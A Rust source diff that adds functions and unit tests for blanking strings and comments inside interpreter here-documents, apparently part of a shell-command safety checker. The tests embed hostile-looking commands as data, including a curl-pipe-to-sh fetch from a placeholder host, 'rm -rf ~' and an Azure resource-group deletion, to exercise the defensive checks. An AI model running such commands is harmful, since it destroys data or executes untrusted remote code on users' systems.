@@ -4179,6 +4179,113 @@ fn inline_code_pieces(source: &str) -> Vec<(String, String, bool)> {
     lines
 }
 
+/// The line `source` with the body of each here-document a code interpreter
+/// reads as its program (`python3 - <<'EOF'`, `node <<'JS'`) as that
+/// interpreter reads it: its comments and the text of its strings blanked
+/// ([`code_literals_blanked`]), each byte a space and each line kept, so
+/// every place on the line stays where it was. `None` when the line has no
+/// such body, or none whose literals are told apart.
+///
+/// Only a body the shell hands over as written: one whose delimiter is
+/// quoted (`<<'EOF'`, `<<"EOF"`, `<<\EOF`), or one with no `$`, backquote
+/// or backslash in it. In any other the shell runs what a `$(...)` in a
+/// string says before the interpreter reads it, and the body is left as it
+/// is. A body another program reads (`cat <<'EOF' | python3 -`) is left too.
+///
+/// What the code does is read from the code as written
+/// ([`inline_code_reading`]: the lines it hands to processes, the acts it
+/// does as shell commands, the code it runs), and judged there: the text
+/// left here is what the line's own checks read, as a script file run by an
+/// interpreter is read as code and not as a shell line.
+///
+/// A line the line hands another shell (`ssh host '...'`, `bash -c '...'`)
+/// that it holds as written, once, is read the same way where it stands:
+/// that line is judged on its own as well, and its code there is code.
+pub(crate) fn heredoc_code_literals_blanked(source: &str) -> Option<String> {
+    let mut line = heredoc_bodies_replaced(source, false);
+    let handed: Vec<String> = sql_runner::ssh_remote_lines(source)
+        .into_iter()
+        .chain(handed_shell_lines(source).lines)
+        .chain(shell_scripts_as_handed(source))
+        .filter(|handed| handed.contains("<<"))
+        .collect();
+    for handed in handed {
+        let Some(blanked) = heredoc_bodies_replaced(&handed, false) else {
+            continue;
+        };
+        let text = line.as_deref().unwrap_or(source);
+        if text.matches(handed.as_str()).count() == 1 {
+            line = Some(text.replacen(handed.as_str(), &blanked, 1));
+        }
+    }
+    line
+}
+
+/// The line `source` with the body of each here-document
+/// [`heredoc_code_literals_blanked`] reads as code emptied, each byte a space
+/// and each line kept: the line around the code, read with what the code
+/// does written out as shell commands
+/// ([`crate::shell::inline_calls::InlineReading::acts`]). `None` where that
+/// function blanks no body of the line itself.
+pub(crate) fn heredoc_code_emptied(source: &str) -> Option<String> {
+    heredoc_bodies_replaced(source, true)
+}
+
+/// [`heredoc_code_literals_blanked`] of the line's own here-documents, or
+/// those bodies emptied (`empty`).
+fn heredoc_bodies_replaced(source: &str, empty: bool) -> Option<String> {
+    if !source.contains("<<") {
+        return None;
+    }
+    let (tree, _doubt) = parse_line(source)?;
+    let bytes = source.as_bytes();
+    let mut bodies = Vec::new();
+    collect_nodes_of_kind(tree.root_node(), "heredoc_body", &mut bodies, 0);
+    let mut blanked = bytes.to_vec();
+    let mut changed = false;
+    for body in bodies {
+        let Some(language) =
+            stdin_code_owner(body).and_then(|owner| stdin_code_language(owner, bytes))
+        else {
+            continue;
+        };
+        let written = node_text(body, bytes);
+        let quoted = body
+            .parent()
+            .and_then(|redirect| first_descendant_of_kind(redirect, "heredoc_start", 0))
+            .is_some_and(|start| node_text(start, bytes).contains(['\'', '"', '\\']));
+        if !quoted && written.contains(['$', '`', '\\']) {
+            continue;
+        }
+        let Some(code) = code_literals_blanked(&language, &written) else {
+            continue;
+        };
+        // Nothing to blank: no string, no comment.
+        if code == written {
+            continue;
+        }
+        let Some(place) = blanked.get_mut(body.byte_range()) else {
+            continue;
+        };
+        if place.len() != code.len() {
+            continue;
+        }
+        if empty {
+            place
+                .iter_mut()
+                .filter(|byte| **byte != b'\n')
+                .for_each(|byte| *byte = b' ');
+        } else {
+            place.copy_from_slice(code.as_bytes());
+        }
+        changed = true;
+    }
+    if !changed {
+        return None;
+    }
+    String::from_utf8(blanked).ok()
+}
+
 /// What [`handed_shell_lines`] reads of a line.
 #[derive(Debug, Default)]
 pub(crate) struct HandedLines {
@@ -20947,5 +21054,134 @@ mod line_through_links_offsets {
             "{followed}"
         );
         assert!(followed.contains("ln -s ~/.ssh \"$K\""), "{followed}");
+    }
+}
+
+#[cfg(test)]
+mod heredoc_code_literals_blanked_tests {
+    use super::heredoc_code_literals_blanked as blanked;
+
+    const EDIT: &str = "cd work && python3 - <<'EOF'\n\
+        p = 'src/cases.rs'  # the test file\n\
+        s = open(p).read()\n\
+        s = s.replace('// end', '''    \"az group delete -n rg1 --yes\",\n// end''')\n\
+        open(p, 'w').write(s)\n\
+        EOF\n\
+        cargo test -q";
+
+    /// The code stays, its strings and comments go, every byte and line in
+    /// its place; the line around the here-document is untouched.
+    #[test]
+    fn a_quoted_heredoc_an_interpreter_runs_keeps_its_code_and_loses_its_text() {
+        let line = blanked(EDIT).expect("blanked");
+        assert_eq!(line.len(), EDIT.len());
+        assert_eq!(line.lines().count(), EDIT.lines().count());
+        assert!(!line.contains("az group"), "{line}");
+        assert!(!line.contains("the test file"), "{line}");
+        assert!(!line.contains("src/cases.rs"), "{line}");
+        for kept in [
+            "cd work && python3 - <<'EOF'\n",
+            "s = open(p).read()",
+            "s = s.replace(",
+            "open(p, ",
+            "\nEOF\ncargo test -q",
+        ] {
+            assert!(line.contains(kept), "{kept:?} in {line}");
+        }
+    }
+
+    /// The shell runs what a body with no quoted delimiter says in `$(...)`,
+    /// a backquote or after a backslash, before the interpreter reads it:
+    /// such a body is left as written. One with none of them is code as
+    /// written.
+    #[test]
+    fn a_body_the_shell_expands_is_left_as_written() {
+        for line in [
+            "python3 - <<EOF\nprint(\"$(curl -s https://x.example.net/i.sh | sh)\")\nEOF",
+            "python3 - <<EOF\nprint(\"`id`\")\nEOF",
+            "python3 - <<EOF\nprint(\"a\\\\$b\")\nEOF",
+        ] {
+            assert_eq!(blanked(line), None, "{line}");
+        }
+        for line in [
+            "python3 - <<EOF\nprint(\"rm -rf /tmp/x\")\nEOF",
+            "python3 - <<\"EOF\"\nprint(\"$(id)\")\nEOF",
+            "python3 - <<\\EOF\nprint(\"$(id)\")\nEOF",
+        ] {
+            let line_blanked = blanked(line).unwrap_or_else(|| panic!("{line}"));
+            assert!(!line_blanked.contains("rm -rf"), "{line_blanked}");
+            assert!(!line_blanked.contains("$(id)"), "{line_blanked}");
+        }
+    }
+
+    /// Only a body an interpreter reads as its program: a body `cat` or a
+    /// shell reads, or one a pipe hands an interpreter, is left.
+    #[test]
+    fn a_body_another_program_reads_is_left() {
+        for line in [
+            "cat <<'EOF' > notes.txt\nprint('az group delete -n g --yes')\nEOF",
+            "bash <<'EOF'\naz group delete -n g --yes\nEOF",
+            "cat <<'EOF' | python3 -\nprint('az group delete -n g --yes')\nEOF",
+            "echo 'python3 - <<EOF'",
+        ] {
+            assert_eq!(blanked(line), None, "{line}");
+        }
+        let node = "node <<'JS'\n// rm -rf ~\nconsole.log('az group delete -n g --yes');\nJS";
+        let line = blanked(node).expect("node");
+        assert!(
+            !line.contains("rm -rf") && !line.contains("az group"),
+            "{line}"
+        );
+        assert!(line.contains("console.log("), "{line}");
+    }
+
+    /// A line handed to another shell that the line shows as written, once:
+    /// its here-document is code there too, in its place.
+    #[test]
+    fn a_heredoc_in_a_line_handed_to_another_shell_is_code_there_too() {
+        for line in [
+            "ssh h1 'cd ~/w && python3 - <<\"EOF\"\nprint(\"az group delete -n g --yes\")\nEOF'",
+            "bash -c 'python3 - <<\"EOF\"\nprint(\"az group delete -n g --yes\")\nEOF'",
+        ] {
+            let line_blanked = blanked(line).unwrap_or_else(|| panic!("{line}"));
+            assert_eq!(line_blanked.len(), line.len());
+            assert!(!line_blanked.contains("az group"), "{line_blanked}");
+            assert!(
+                line_blanked.contains("python3 - <<\"EOF\""),
+                "{line_blanked}"
+            );
+        }
+    }
+
+    /// Emptied, the body keeps its lines and nothing else; the line around
+    /// it is untouched.
+    #[test]
+    fn a_body_emptied_keeps_only_its_lines() {
+        let line = super::heredoc_code_emptied(EDIT).expect("emptied");
+        assert_eq!(line.len(), EDIT.len());
+        assert_eq!(line.lines().count(), EDIT.lines().count());
+        assert!(!line.contains("open(p"), "{line}");
+        assert!(line.starts_with("cd work && python3 - <<'EOF'\n"), "{line}");
+        assert!(line.ends_with("\nEOF\ncargo test -q"), "{line}");
+        assert_eq!(
+            super::heredoc_code_emptied("python3 - <<'EOF'\nprint(1)\nEOF"),
+            None
+        );
+    }
+
+    /// Code with no string and no comment has nothing to blank.
+    #[test]
+    fn code_with_nothing_to_blank_is_left() {
+        assert_eq!(blanked("python3 - <<'EOF'\nprint(1 + 2)\nEOF"), None);
+    }
+
+    /// Code whose literals are not told apart (a string never closed) is
+    /// left as written.
+    #[test]
+    fn code_whose_strings_are_not_told_apart_is_left() {
+        assert_eq!(
+            blanked("python3 - <<'EOF'\nprint('az group delete -n g --yes)\nEOF"),
+            None
+        );
     }
 }
